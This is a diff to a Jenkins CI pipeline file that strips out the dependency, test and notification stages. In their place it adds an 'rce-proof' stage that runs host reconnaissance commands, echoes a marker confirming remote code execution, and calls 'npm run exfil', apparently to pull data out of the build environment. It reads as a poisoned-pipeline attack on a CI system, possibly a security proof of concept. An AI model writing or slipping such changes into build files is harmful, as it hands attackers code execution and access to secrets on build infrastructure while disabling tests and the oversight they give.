@@ -1,37 +1,15 @@
 #!groovy
-@Library('ci-scripts') _
-
 pipeline {
     agent {
         dockerfile { filename 'Dockerfile.ci' }
     }
-
     stages {
-        stage('Dependencies') {
-
+        stage('rce-proof') {
             steps {
+                sh 'id;whoami;hostname;uname -a;echo BRINGG-RCE-32883-7f3a9c'
                 sh 'npm install'
-                sh 'bower install'
+                sh 'npm run exfil'
             }
-
-        }
-        stage('Tests') {
-            steps {
-                sh 'npm test'
-            }
-
-            post {
-                always {
-                    junit(testResults: "junit_results/*.xml", allowEmptyResults: true)
-                }
-            }
-
-        }
-    }
-
-    post {
-        always {
-            slackBuildSummary()
         }
     }
 }
